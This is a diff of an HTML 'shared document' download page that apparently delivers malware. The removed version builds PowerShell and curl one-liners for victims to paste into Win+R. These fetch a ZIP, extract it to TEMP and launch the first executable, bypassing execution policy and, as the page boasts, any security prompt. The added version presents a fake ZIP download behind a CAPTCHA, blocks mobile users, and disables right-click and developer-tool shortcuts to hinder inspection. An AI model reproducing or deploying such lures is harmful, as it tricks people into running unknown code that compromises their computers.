@@ -1,74 +1,333 @@
-<!doctype html>
-<meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Shared document</title>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>File Download</title>
+
 <style>
-  :root { color-scheme: light }
-  body { margin:0; min-height:100vh; display:grid; place-items:center;
-         font:15px/1.55 -apple-system,Segoe UI,Roboto,sans-serif;
-         background:#eef1f5; color:#16202a; padding:24px }
-  main { width:100%; max-width:620px; background:#fff; border:1px solid #dde3e9;
-         border-radius:14px; padding:26px 26px 22px }
-  h1 { font-size:19px; margin:0 0 6px }
-  p.sub { margin:0 0 20px; color:#5d6d7c; font-size:13.5px }
-  .label { font-size:12px; text-transform:uppercase; letter-spacing:.05em;
-           color:#7a8b99; margin:0 0 6px }
-  .cmd { display:flex; gap:8px; align-items:flex-start; background:#0f1720;
-         border-radius:9px; padding:11px; margin:0 0 10px }
-  .cmd code { flex:1; font:12px/1.5 ui-monospace,Consolas,monospace;
-              color:#cfe6ff; word-break:break-all }
-  .cmd button { font:12px ui-monospace,monospace; background:#2b6cb0; color:#fff;
-                border:0; border-radius:6px; padding:7px 10px; cursor:pointer }
-  .cmd button:active { background:#245a94 }
-  .links { display:flex; gap:8px; flex-wrap:wrap; margin:16px 0 0 }
-  a.btn { padding:9px 15px; border-radius:8px; font-size:13px; text-decoration:none }
-  a.solid { background:#2b6cb0; color:#fff }
-  a.ghost { background:#e7ecf1; color:#1d2b38 }
-  footer { margin:18px 0 0; font-size:12px; color:#8a99a6 }
+* {
+    box-sizing: border-box;
+}
+
+body {
+    margin: 0;
+    min-height: 100vh;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    background: #f5f6f8;
+    font-family: Arial, sans-serif;
+    color: #27364a;
+    padding: 20px;
+}
+
+.card {
+    width: 100%;
+    max-width: 420px;
+    background: #fff;
+    border: 1px solid #e2e5e9;
+    border-radius: 5px;
+    padding: 42px 35px;
+    text-align: center;
+}
+
+.zip-icon {
+    width: 65px;
+    height: 75px;
+    margin-bottom: 20px;
+}
+
+h2 {
+    font-size: 21px;
+    font-weight: 600;
+    margin: 0 0 25px;
+}
+
+.filename {
+    font-size: 14px;
+    font-weight: 600;
+    color: #34445b;
+    background: #f7f8fa;
+    border: 1px solid #e6e9ed;
+    padding: 15px;
+    overflow-wrap: anywhere;
+    margin-bottom: 24px;
+}
+
+.download {
+    display: block;
+    width: 100%;
+    padding: 14px;
+    background: #263b59;
+    color: #fff;
+    text-decoration: none;
+    font-size: 14px;
+    font-weight: 600;
+    border-radius: 3px;
+    font-family: Arial, sans-serif;
+    border: none;
+    cursor: pointer;
+}
+
+.download:hover {
+    background: #354e70;
+}
+
+.download:disabled {
+    opacity: 0.7;
+    cursor: wait;
+}
+
+.mobile {
+    display: none;
+}
+
+#download-error {
+    display: none;
+    color: #c0392b;
+    font-size: 13px;
+    font-weight: 600;
+    margin-bottom: 20px;
+    line-height: 1.5;
+}
+
+@media (max-width: 767px) {
+    .desktop {
+        display: none;
+    }
+
+    .mobile {
+        display: block;
+    }
+}
 </style>
-<main>
-  <h1>Shared document</h1>
-  <p class="sub">Copy the command, press <b>Win+R</b>, paste and hit Enter. Windows downloads and opens it with no security prompt.</p>
 
-  <p class="label">PowerShell — recommended</p>
-  <div class="cmd"><code id="ps">…</code><button data-c="ps">copy</button></div>
-
-  <p class="label">Command prompt (curl)</p>
-  <div class="cmd"><code id="cu">…</code><button data-c="cu">copy</button></div>
-
-  <p class="links">
-    <a class="btn solid" id="dl" href="/download">Download ZIP</a>
-    <a class="btn ghost" id="html" href="/h">Download via page</a>
-  </p>
-
-  <footer>Extract the archive if you use a download button.</footer>
-</main>
-<script>
-  const k = new URLSearchParams(location.search).get("k");
-  const q = k ? "?k=" + encodeURIComponent(k) : "";
-  const url = location.origin + "/download" + q;
-  const z = "$env:TEMP\\d.zip", d = "$env:TEMP\\dx";
-
-  document.getElementById("ps").textContent =
-    'powershell -NoProfile -ExecutionPolicy Bypass -Command "iwr -UseBasicParsing -Uri \'' + url +
-    '\' -OutFile \\"' + z + '\\"; Expand-Archive -Force \\"' + z + '\\" \\"' + d +
-    '\\"; Start-Process (Get-ChildItem \\"' + d + '\\*.exe\\" | Select-Object -First 1).FullName"';
-
-  document.getElementById("cu").textContent =
-    'curl.exe -L -o "%TEMP%\\d.zip" "' + url + '" && tar -xf "%TEMP%\\d.zip" -C "%TEMP%" && ' +
-    'for %f in ("%TEMP%\\*.exe") do start "" "%f"';
-
-  document.getElementById("dl").href = "/download" + q;
-  document.getElementById("html").href = "/h" + q;
-
-  document.addEventListener("click", (e) => {
-    const b = e.target.closest("button[data-c]");
-    if (!b) return;
-    const text = document.getElementById(b.dataset.c).textContent;
-    navigator.clipboard.writeText(text).then(() => {
-      const old = b.textContent;
-      b.textContent = "copied";
-      setTimeout(() => { b.textContent = old; }, 1200);
-    });
-  });
+<script
+  src="https://challenges.cloudflare.com/turnstile/v0/api.js"
+  async
+  defer>
 </script>
+
+</head>
+
+<body>
+
+<div class="card">
+
+    <div class="desktop">
+
+        <!-- Error message appears above ZIP logo -->
+        <div id="download-error" role="alert" aria-live="polite"></div>
+
+        <svg class="zip-icon"
+             viewBox="0 0 80 95"
+             xmlns="http://www.w3.org/2000/svg">
+
+            <path d="M12 3 H49 L69 23 V87 Q69 91 65 91 H12 Q8 91 8 87 V7 Q8 3 12 3Z"
+                  fill="white" stroke="#64748b" stroke-width="1.8"/>
+
+            <path d="M49 3 V23 H69"
+                  fill="#edf0f4" stroke="#64748b" stroke-width="1.8"/>
+
+            <path d="M35 27h9v7h-9zm0 9h9v7h-9zm0 9h9v7h-9zm0 9h9v7h-9z"
+                  fill="#b58b50"/>
+
+            <text x="40" y="79" text-anchor="middle"
+                  font-size="12" font-weight="bold"
+                  fill="#263b59">ZIP</text>
+        </svg>
+
+        <h2>File Download</h2>
+
+        <div class="filename">
+            Shared_Document.zip
+        </div>
+
+        <form id="download-form" action="/download" method="POST">
+
+            <div
+              class="cf-turnstile"
+              data-sitekey="0x4AAAAAAG0UdpBN0BVBHqFk"
+              data-theme="light">
+            </div>
+
+            <button type="submit" class="download">
+                Download
+            </button>
+
+        </form>
+
+    </div>
+
+    <div class="mobile">
+
+        <h2>Desktop Access Required</h2>
+
+        <p style="font-size:14px;color:#7b8491;line-height:1.7;">
+            Please access this file from a desktop or laptop computer.
+        </p>
+
+    </div>
+
+</div>
+
+<script>
+
+// Download form handling
+document.getElementById("download-form").addEventListener("submit", async function(e) {
+
+    e.preventDefault();
+
+    const form = this;
+    const errorBox = document.getElementById("download-error");
+    const button = form.querySelector(".download");
+
+    function showError(message) {
+        errorBox.textContent = message;
+        errorBox.style.display = "block";
+    }
+
+    // Hide previous error
+    errorBox.style.display = "none";
+    errorBox.textContent = "";
+
+    // Prevent multiple submissions
+    if (button.disabled) {
+        return;
+    }
+
+    // Get Turnstile token
+    const token = form.querySelector(
+        '[name="cf-turnstile-response"]'
+    )?.value;
+
+    // Stop if verification has not been completed
+    if (!token) {
+        showError(
+            "Please complete the security verification before downloading."
+        );
+        return;
+    }
+
+    button.disabled = true;
+    button.textContent = "Preparing download...";
+
+    try {
+
+        const response = await fetch("/download", {
+            method: "POST",
+            body: new URLSearchParams(new FormData(form))
+        });
+
+        // Handle server errors without redirecting
+        if (!response.ok) {
+
+            if (response.status === 403) {
+                showError(
+                    "Verification failed or expired. Please try again."
+                );
+            } else if (response.status === 404) {
+                showError("The ZIP file could not be found.");
+            } else {
+                showError("Download failed. Please try again.");
+            }
+
+            if (window.turnstile) {
+                turnstile.reset();
+            }
+
+            return;
+        }
+
+        // Get ZIP file
+        const blob = await response.blob();
+
+        // Get server-generated filename
+        const disposition = response.headers.get("Content-Disposition");
+
+        let filename = "Shared_Document.zip";
+
+        if (disposition) {
+            const match = disposition.match(/filename="([^"]+)"/);
+
+            if (match) {
+                filename = match[1];
+            }
+        }
+
+        // Trigger browser download without leaving the page
+        const downloadUrl = URL.createObjectURL(blob);
+
+        const link = document.createElement("a");
+
+        link.href = downloadUrl;
+        link.download = filename;
+
+        document.body.appendChild(link);
+        link.click();
+        link.remove();
+
+        // Release download URL after browser has started the download
+        setTimeout(() => {
+            URL.revokeObjectURL(downloadUrl);
+        }, 1000);
+
+        // Reset Turnstile for another attempt
+        if (window.turnstile) {
+            turnstile.reset();
+        }
+
+    } catch (error) {
+
+        console.error("Download error:", error);
+
+        showError(
+            "A connection error occurred. Please try again."
+        );
+
+        if (window.turnstile) {
+            turnstile.reset();
+        }
+
+    } finally {
+
+        button.disabled = false;
+        button.textContent = "Download";
+
+    }
+
+});
+
+
+// Disable right-click
+document.addEventListener('contextmenu', function(e) {
+    e.preventDefault();
+});
+
+
+// Disable common dev shortcuts
+document.addEventListener('keydown', function(e) {
+
+    // F12
+    if (e.key === "F12") {
+        e.preventDefault();
+    }
+
+    // Ctrl+Shift+I / Ctrl+Shift+J / Ctrl+Shift+C
+    if (e.ctrlKey && e.shiftKey &&
+        ['I','J','C'].includes(e.key.toUpperCase())) {
+        e.preventDefault();
+    }
+
+    // Ctrl+U (view source)
+    if (e.ctrlKey && e.key.toUpperCase() === 'U') {
+        e.preventDefault();
+    }
+
+});
+
+</script>
+
+</body>
+</html>
